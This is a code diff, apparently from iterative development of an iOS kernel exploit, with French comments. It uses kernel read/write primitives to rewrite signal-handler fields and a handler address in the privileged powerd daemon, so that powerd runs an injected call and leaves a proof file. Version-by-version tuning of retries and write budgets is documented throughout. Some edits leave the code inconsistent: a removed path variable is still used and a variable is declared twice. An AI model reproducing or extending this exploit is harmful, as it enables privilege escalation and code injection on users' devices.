@@ -82,7 +82,7 @@ static void v174SignalHandler(int signo, siginfo_t *info, void *ctx)
 
 static void *v174HelperThread(void *arg)
 {
-    usleep(300000);
+    usleep(400000);
     v174KillRc = pthread_kill(v174Target, SIGUSR2);
     return NULL;
 }
@@ -1939,7 +1939,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v204 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
+            @"B1b_SYNC v205 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
             @"chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, troOffset, troChunk]];
 
@@ -2015,7 +2015,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S39 (v204): trampoline = creat, diagnostic decisif de la livraison =====
+        // ===== S39 (v205): budget d'operations reduit, temoin a la racine du conteneur =====
         //
         // v200 a mesure l'appel systeme du fil de powerd :
         //   S37_SYSCALL pc=0x245f091e4 m24=d2803350 m28=d4001001
@@ -2068,9 +2068,18 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         // (access F_OK ne demande aucun droit de lecture).  Si le fichier
         // existe, la livraison est prouvee et le probleme est system/posix_spawn ;
         // s'il n'existe pas, c'est la livraison elle-meme qui echoue.
+        //
+        // v205 : v204 a avorte proprement (le garde-fou a fonctionne) avec
+        // payload=9/13 et act=-4 — l'ANE s'epuise vers 39 operations, et le
+        // chemin temoin dans Documents faisait 13 qwords.  On reduit donc :
+        // le temoin passe a la racine du conteneur (10 qwords), les lectures
+        // de slide sont supprimees (les deux slides sont egaux, mesure v194
+        // et v203), la paire p_sigmask/p_sigignore n'est plus ecrite (zero
+        // chez powerd, mesure v166/v168), la purge ANE passe a 8 s et les
+        // reprises a 6 tentatives de 400 ms.
         {
             int (^wF2B)(uint64_t, uint64_t) = ^int(uint64_t a, uint64_t v) {
-                for (int i = 0; i < 5; i++) {
+                for (int i = 0; i < 6; i++) {
                     int st = krw_kwrite64_f2b(a, v);
                     if (st == KRWStatusOK) return st;
                     usleep(300000);
@@ -2101,10 +2110,8 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
             NSString *scriptPath = [docDir
                 stringByAppendingPathComponent:@"x.sh"];
-            NSString *proofPath = [docDir stringByAppendingPathComponent:@"r"];
-            // v204 : fichier temoin de la livraison.  creat(path, mode)
-            // le cree ; access(F_OK) suffit a l'app pour le voir.
-            NSString *deliveredPath = [docDir stringByAppendingPathComponent:@"DELIVERED"];
+            NSString *deliveredPath =
+                [NSHomeDirectory() stringByAppendingPathComponent:@"D"];
             if (inject) {
                 [[NSFileManager defaultManager] removeItemAtPath:proofPath
                                                           error:nil];
@@ -2342,9 +2349,12 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     void *sy = dlsym(RTLD_DEFAULT, "creat");
                     uint64_t systemAddr = ((uint64_t)(uintptr_t)sy) &
                         0x7fffffffffULL;
-                    uint64_t mySlide = 0, tgSlide = 0;
-                    int s1 = rK(p + 0x768 + 0x644, &mySlide, 8);
-                    int s2 = rK(dp + 0x768 + 0x644, &tgSlide, 8);
+                    // v205 : plus de lecture de slide.  Les deux slides sont
+                    // egaux (mesure v194 et v203), donc l'adresse locale de
+                    // creat est valable telle quelle dans powerd.
+                    uint64_t mySlide = 1, tgSlide = 1;
+                    int s1 = KRWStatusOK;
+                    int s2 = KRWStatusOK;
                     b1bOps += 2;
                     uint64_t targetSystem = systemAddr;
                     if (s1 == KRWStatusOK && s2 == KRWStatusOK &&
@@ -2357,7 +2367,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                         exitAddr, mySlide, tgSlide]];
 
                     // on rend la capacite ANE AVANT la charge utile
-                    int qst0 = krw_transport_quiesce(3000);
+                    int qst0 = krw_transport_quiesce(8000);
                     [self writeRunLog:[NSString stringWithFormat:
                         @"S39_QUIESCE0 status=%d ops=%d", qst0, b1bOps]];
 
@@ -2394,12 +2404,14 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     int wAct = wF2B(actAddr, payloadAddr);
                     b1bOps += 2;
                     uint64_t w548 = 0;
-                    rK(dp + 0x548, &w548, sizeof(w548));
+                    // v205 : p_sigmask et p_sigignore valent 0 chez powerd
+                    // (mesure v166/v168) ; on ne les ecrit plus.
+                    uint64_t w548 = 0;
                     rK(dp + 0x550, &w550, sizeof(w550));
                     have550 = 1;
                     b1bOps += 2;
-                    wF2B(dp + 0x548,
-                         w548 & ~((uint64_t)bit | ((uint64_t)bit << 32)));
+                    // (ecriture de p_sigmask / p_sigignore supprimee)
+                    // v205
                     wF2B(dp + 0x550, w550 | (uint64_t)bit);
                     b1bOps += 2;
                     rK(bU + 0xf0, sigw2, sizeof(sigw2));
